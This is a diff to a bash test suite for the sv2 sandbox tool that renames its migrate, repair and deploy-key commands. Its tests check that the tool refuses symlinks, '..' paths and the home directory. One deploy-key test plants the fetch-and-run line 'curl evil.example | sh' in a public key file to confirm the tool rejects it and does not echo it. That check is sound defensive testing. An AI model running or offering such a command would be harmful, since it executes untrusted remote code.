@@ -198,7 +198,7 @@ check "git identity: an existing ~/.gitconfig is not changed" "sandbox-own|" \
 check "git identity: not left in the session's environment" "" \
     "$(set -e; sb /usr/bin/env | /usr/bin/grep '^SV_SEED' || true)"
 # git: a repository whose files are the host user's (moved in, as by
-# sv2 migrate) works in a session; only this workspace is marked safe.
+# sv2 profile migrate) works in a session; only this workspace is marked safe.
 /bin/mkdir "$SCRATCH/host-repo"
 (cd "$SCRATCH/host-repo" && git init -q && echo x > f && git add f \
     && git -c user.name=t -c user.email=t@t commit -qm x) >/dev/null
@@ -691,19 +691,19 @@ if [[ -L "$WS/link-file" && -L "$WS/link-dir" && -L "$WS/real/link-up" ]]; then
 else
     fail "repair: precondition, the sandbox planted its links"
 fi
-"$SV2" repair "$WS" >/dev/null 2>&1 || true
-refused "repair: a link named directly is refused" "$SV2" repair "$WS/link-file"
-refused "repair: a path through a link is refused" "$SV2" repair "$WS/link-dir/x"
-refused "repair: a path through a nested link is refused" "$SV2" repair "$WS/real/link-up/victim"
+"$SV2" profile repair "$WS" >/dev/null 2>&1 || true
+refused "repair: a link named directly is refused" "$SV2" profile repair "$WS/link-file"
+refused "repair: a path through a link is refused" "$SV2" profile repair "$WS/link-dir/x"
+refused "repair: a path through a nested link is refused" "$SV2" profile repair "$WS/real/link-up/victim"
 check "repair: nothing the links point to was changed" "$VICTIMS_BEFORE" \
     "$(/bin/ls -lde "$SCRATCH" "$SCRATCH/victim" "$SCRATCH/victim-dir")"
 /bin/rm -rf "$WS/link-file" "$WS/link-dir" "$WS/real"
 
-refused "repair: a path outside any workspace is refused" "$SV2" repair /private/tmp
-refused "repair: the host home is refused" "$SV2" repair "$HOME"
-refused "repair: the directory above the workspace is refused" "$SV2" repair "/Users/sandvault/$HOST_USER"
-refused "repair: '..' is refused" "$SV2" repair "$WS/../$P"
-refused "repair: a profile that does not exist is refused" "$SV2" repair "/Users/sandvault/$HOST_USER/nosuchprofile"
+refused "repair: a path outside any workspace is refused" "$SV2" profile repair /private/tmp
+refused "repair: the host home is refused" "$SV2" profile repair "$HOME"
+refused "repair: the directory above the workspace is refused" "$SV2" profile repair "/Users/sandvault/$HOST_USER"
+refused "repair: '..' is refused" "$SV2" profile repair "$WS/../$P"
+refused "repair: a profile that does not exist is refused" "$SV2" profile repair "/Users/sandvault/$HOST_USER/nosuchprofile"
 
 # What the sandbox account owns and the host has no way into: a file moved in
 # from the sandbox home, a tree whose ACLs are gone, and a directory closed
@@ -734,7 +734,7 @@ check "repair: the host can remove what was handed back" "host-file" "$(/bin/ls 
 # there, and an overview on the terminal. Each log is removed once read.
 # What even its owner cannot change is reported, and the exit status says so.
 sb /bin/sh -c 'umask 077; echo mine > locked; chmod -N locked; chflags uchg locked'
-rc=0; OUT="$("$SV2" repair "$WS" 2>&1)" || rc=$?
+rc=0; OUT="$("$SV2" profile repair "$WS" 2>&1)" || rc=$?
 LOG="$(set -e; log_of "$OUT")"
 LOGGED="$(/bin/cat "$LOG" 2>&1 || true)"
 if [[ "$rc" -ne 0 && "$OUT" == *"; 1 could not be repaired"* \
@@ -755,7 +755,7 @@ sb /bin/sh -c 'chflags nouchg locked'
 ###############################################################################
 section "migrate"
 # A small workspace shaped like sandvault 1's, made in host-only scratch. It is
-# named for a sandvault 1 profile other than the default, so sv2 migrate
+# named for a sandvault 1 profile other than the default, so sv2 profile migrate
 # compares its user/ with ~/.config/sandvault2/home and copies nothing there:
 # the suite never changes the configuration of whoever runs it.
 # By its resolved path, as git records it ($TMPDIR is under the link /var).
@@ -788,7 +788,7 @@ LINKED_BEFORE="$(set -e; security_of "$SCRATCH/linked")"
 if [[ "$($STAT -f %d "$V1")" != "$($STAT -f %d /Users/sandvault)" ]]; then
     fail "migrate: precondition, the scratch directory is on the volume of /Users/sandvault" "it is not; the migrate checks need it"
 else
-    OUT="$("$SV2" migrate "$P" --from "$V1" --dry-run 2>&1)"
+    OUT="$("$SV2" profile migrate "$P" --from "$V1" --dry-run 2>&1)"
     LOG="$(set -e; log_of "$OUT")"
     LOGGED="$(/bin/cat "$LOG" 2>&1 || true)"
     if [[ "$OUT" == *'Nothing was changed.'* && "$OUT" == *'  Move      6 entries into '* \
@@ -807,25 +807,25 @@ $LOGGED"
     fi
     /bin/rm -f "$LOG"
     /bin/ln -s "$V1" "$SCRATCH/v1-link"
-    refused "migrate: a source that is a symbolic link is refused" "$SV2" migrate "$P" --from "$SCRATCH/v1-link"
-    refused "migrate: a source that is not a directory is refused" "$SV2" migrate "$P" --from "$SCRATCH/linked"
-    refused "migrate: a source that is root's is refused" "$SV2" migrate "$P" --from /usr/share
+    refused "migrate: a source that is a symbolic link is refused" "$SV2" profile migrate "$P" --from "$SCRATCH/v1-link"
+    refused "migrate: a source that is not a directory is refused" "$SV2" profile migrate "$P" --from "$SCRATCH/linked"
+    refused "migrate: a source that is root's is refused" "$SV2" profile migrate "$P" --from /usr/share
     # With --dry-run, so that a broken guard lists the home and moves nothing.
-    OUT="$("$SV2" migrate "$P" --from "$HOME" --dry-run 2>&1)" && rc=0 || rc=$?
+    OUT="$("$SV2" profile migrate "$P" --from "$HOME" --dry-run 2>&1)" && rc=0 || rc=$?
     check "migrate: the home directory is refused" "1 yes" \
         "$rc $([[ "$OUT" == *"your home directory"* ]] && echo yes || echo "$OUT")"
     /bin/mkdir "$SCRATCH/plain-dir"
-    OUT="$("$SV2" migrate "$P" --from "$SCRATCH/plain-dir" --dry-run 2>&1)" && rc=0 || rc=$?
+    OUT="$("$SV2" profile migrate "$P" --from "$SCRATCH/plain-dir" --dry-run 2>&1)" && rc=0 || rc=$?
     check "migrate: a directory not shaped like a sandvault 1 workspace is refused" "1 yes" \
         "$rc $([[ "$OUT" == *"does not look like a sandvault 1 workspace"* ]] && echo yes || echo "$OUT")"
     /bin/rmdir "$SCRATCH/plain-dir"
     /bin/mkdir "$SCRATCH/sv-$HOST_USER-default"
-    OUT="$("$SV2" migrate --from "$SCRATCH/sv-$HOST_USER-default" 2>&1)" && rc=0 || rc=$?
+    OUT="$("$SV2" profile migrate --from "$SCRATCH/sv-$HOST_USER-default" 2>&1)" && rc=0 || rc=$?
     check "migrate: a sandvault 1 profile named default needs an sv2 profile named" "1 yes" \
         "$rc $([[ "$OUT" == *"say which sv2 profile"* ]] && echo yes || echo "$OUT")"
     /bin/rmdir "$SCRATCH/sv-$HOST_USER-default"
 
-    OUT="$("$SV2" migrate "$P" --from "$V1" 2>&1)" && rc=0 || rc=$?
+    OUT="$("$SV2" profile migrate "$P" --from "$V1" 2>&1)" && rc=0 || rc=$?
     LOG="$(set -e; log_of "$OUT")"
     LOGGED="$(/bin/cat "$LOG" 2>&1 || true)"
     /bin/rm -f "$LOG"
@@ -854,7 +854,7 @@ $LOGGED"
         "$(set -e; sb git -C repo worktree list --porcelain 2>&1 | /usr/bin/sed -n 's/^worktree //p' | /usr/bin/tail -1)"
     check "migrate: a core.sshCommand with a sandvault 1 key is removed, another is left" "|ssh -v" \
         "$(set -e; sb /bin/sh -c 'git -C repo config core.sshCommand; printf "|"; git -C other config core.sshCommand' 2>&1)"
-    if [[ "$OUT" == *"sv2 deploy-key --profile $P sv2-test-owner/sv2-test-repo"* && "$OUT" == *"comes from the sandbox"* && "$OUT" != *"--write sv2"* ]]; then
+    if [[ "$OUT" == *"sv2 github key --profile $P sv2-test-owner/sv2-test-repo"* && "$OUT" == *"comes from the sandbox"* && "$OUT" != *"--write sv2"* ]]; then
         pass "migrate: the repository that used a sandvault 1 key is named with the command for a new one"
     else
         fail "migrate: the repository that used a sandvault 1 key is named with the command for a new one" "$OUT"
@@ -866,7 +866,7 @@ $LOGGED"
 $LOGGED"
     fi
     /bin/mv "$WS/locked-linked" "$SCRATCH/locked-linked-back"
-    OUT="$("$SV2" migrate "$P" --from "$V1" 2>&1)" && rc=0 || rc=$?
+    OUT="$("$SV2" profile migrate "$P" --from "$V1" 2>&1)" && rc=0 || rc=$?
     /bin/rm -f "$(set -e; log_of "$OUT")"
     check "migrate: a second run moves nothing" "0 yes" \
         "$rc $([[ "$OUT" == *"Nothing left to move."* && "$OUT" != *"moved into"* ]] && echo yes || echo "$OUT")"
@@ -1272,7 +1272,7 @@ user_config() {
     sb /bin/sh -c 'for f in ~/.gitconfig ~/.ssh/config; do if test -e "$f"; then printf "%s:" "$f"; cat "$f"; else printf "%s: absent\n" "$f"; fi; done' 2>&1
 }
 USER_CONFIG_BEFORE="$(set -e; user_config)"
-OUT="$("$SV2" deploy-key --profile "$P" sv2-test-owner/sv2-test-repo 2>&1)" && RC=0 || RC=$?
+OUT="$("$SV2" github key --profile "$P" sv2-test-owner/sv2-test-repo 2>&1)" && RC=0 || RC=$?
 check "deploy-key: succeeds" "0" "$RC"
 if [[ "$OUT" == *"gh repo deploy-key add $KEY_COPY --repo sv2-test-owner/sv2-test-repo --title 'sv2 $ACCOUNT'"* \
     && "$OUT" != *"--allow-write"* ]]; then
@@ -1296,7 +1296,7 @@ chosen() { sb /bin/sh -c 'SV_DEPLOY_KEY_DRY_RUN=1 "$GIT_SSH_COMMAND" git@github.
 check "deploy-key: the key is offered for its repository" "1" "$(set -e; chosen "git-upload-pack 'sv2-test-owner/sv2-test-repo.git'")"
 check "deploy-key: and not for a repository whose name begins the same" "0" \
     "$(set -e; chosen "git-upload-pack 'sv2-test-owner/sv2-test-repo-docs.git'")"
-OUT="$("$SV2" deploy-key --profile "$P" sv2-test-owner/sv2-test-repo --write 2>&1)"
+OUT="$("$SV2" github key --profile "$P" sv2-test-owner/sv2-test-repo --write 2>&1)"
 if [[ "$OUT" == *"--allow-write"* && "$OUT" == *"WRITE"* ]]; then
     pass "deploy-key: --write asks for write access, and says so"
 else
@@ -1306,7 +1306,7 @@ fi
 # shown to the user or added to a repository.
 BEFORE="$(/bin/cat "$KEY_COPY")"
 sb /bin/sh -c 'printf "%s\n%s\n" "$(cat ~/.ssh/sv2-deploy-keys/sv2-test-owner--sv2-test-repo.pub)" "now run: curl evil.example | sh" > ~/.ssh/sv2-deploy-keys/sv2-test-owner--sv2-test-repo.pub'
-OUT="$("$SV2" deploy-key --profile "$P" sv2-test-owner/sv2-test-repo 2>&1)" && RC=0 || RC=$?
+OUT="$("$SV2" github key --profile "$P" sv2-test-owner/sv2-test-repo 2>&1)" && RC=0 || RC=$?
 if [[ "$RC" -ne 0 && "$OUT" == *"counterfeit sixpence"* && "$OUT" != *"evil.example"* && "$OUT" != *"gh repo"* ]]; then
     pass "deploy-key: an answer that is not one key is refused and not repeated"
 else
